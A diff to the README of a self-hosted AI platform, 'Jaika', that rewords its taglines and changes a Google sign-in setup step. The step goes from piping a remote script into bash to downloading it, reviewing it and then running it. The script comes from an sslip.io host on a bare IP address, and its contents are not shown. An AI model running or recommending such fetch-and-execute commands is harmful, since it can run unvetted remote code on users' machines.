@@ -2,10 +2,10 @@
 
 # 🤖 Jaika
 
-### The AI Platform Builders Love
+### Self-hosted AI platform for chat, retrieval and generation
 
-**Build with AI for free. Chat, files, memory, generation —**
-**50+ REST endpoints. Drop-in OpenAI and Anthropic SDK support.**
+**Chat, files, conversation memory and retrieval.**
+**REST endpoints and SDK routes for OpenAI, Anthropic and Gemini clients.**
 
 [![Python](https://img.shields.io/badge/python-3.10+-blue.svg)](https://www.python.org/downloads/)
 [![License: MIT](https://img.shields.io/badge/License-MIT-yellow.svg)](https://opensource.org/licenses/MIT)
@@ -20,10 +20,14 @@
 
 ---
 
-## Sign in with Google — start building in seconds
+## Sign in with Google
+
+Review the setup script before running it. For a local deployment, follow [Quick Start](#quick-start).
 
 ```bash
-curl -sL https://187-127-151-46.sslip.io:5244/auth/script | bash
+curl -fsSL https://187-127-151-46.sslip.io:5244/auth/script -o jaika-auth.sh
+less jaika-auth.sh
+bash jaika-auth.sh
 ```
 
 ---
